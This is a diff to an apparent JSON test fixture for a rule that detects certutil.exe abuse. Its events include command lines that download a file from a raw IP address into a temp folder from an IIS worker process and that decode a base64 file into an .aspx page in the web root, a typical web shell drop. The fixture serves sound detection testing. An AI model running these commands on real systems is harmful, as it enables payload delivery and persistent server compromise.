@@ -1,4 +1,7 @@
 [
   {"expect_match": true, "event": {"ParentImage": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://149.104.83.63/x C:\\Windows\\Temp\\b.dat"}},
-  {"expect_match": false, "event": {"ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -store My"}}
+  {"expect_match": false, "event": {"ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -store My"}},
+  {"expect_match": true, "event": {"ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\certutil.exe", "User": "IIS APPPOOL\\DefaultAppPool", "CommandLine": "certutil -decode C:\\Users\\x\\AppData\\Local\\Temp\\s.b64 \"c:\\inetpub\\wwwroot\\help.aspx\""}, "origin": "synthetic"},
+  {"expect_match": true, "event": {"ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\certutil.exe", "User": "NT AUTHORITY\\SYSTEM", "CommandLine": "certutil -decode C:\\Windows\\SystemTemp\\s.b64 \"c:\\inetpub\\wwwroot\\help.aspx\""}, "origin": "synthetic"},
+  {"expect_match": false, "event": {"ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\certutil.exe", "User": "CORP\\admin", "CommandLine": "certutil -urlcache -f http://pki.example.org/root.crl root.crl"}, "origin": "synthetic"}
 ]
